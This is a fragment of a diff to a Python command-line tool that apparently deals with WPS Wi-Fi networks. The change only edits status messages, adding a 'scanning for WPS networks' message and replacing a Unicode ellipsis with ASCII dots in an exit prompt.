+                        print(f'{info} No BSSID specified -- scanning for WPS networks...')
                     network_info = scanner.prompt_network()
                     if network_info:
                         args.bssid = network_info[0]
@@ -2800,7 +2800,7 @@ if __name__ == '__main__':
         except KeyboardInterrupt:
             if args.loop:
                 if input(f"\n{ask} Exit? [N/y] ").lower() == 'y':
-                    print(f"\n{info} Exiting…")
+                    print(f"\n{info} Exiting...")
                     break
                 else:
                     args.bssid = None
